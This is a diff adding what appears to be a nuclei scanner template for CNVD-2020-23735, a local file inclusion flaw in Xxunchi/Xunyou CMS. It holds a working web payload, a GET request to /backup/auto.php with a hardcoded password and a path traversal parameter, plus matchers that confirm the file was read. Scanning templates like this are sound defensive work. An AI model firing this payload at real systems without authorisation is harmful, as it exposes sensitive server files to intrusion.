@@ -1,0 +1,32 @@
+id: CNVD-2020-23735
+name: Xxunchi CMS - Local File Inclusion
+author: princechaddha
+severity: high
+description: Xunyou CMS is vulnerable to local file inclusion. Attackers can use vulnerabilities to obtain sensitive information.
+tags:
+- cnvd
+- cnvd2020
+- xunchi
+- lfi
+- vuln
+- nuclei
+references:
+- https://www.cnvd.org.cn/flaw/show/2025171
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /backup/auto.php?password=NzbwpQSdbY06Dngnoteo2wdgiekm7j4N&path=../backup/auto.php
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - NzbwpQSdbY06Dngnoteo2wdgiekm7j4Ndisplay_errors
+  - type: status
+    status:
+    - 200
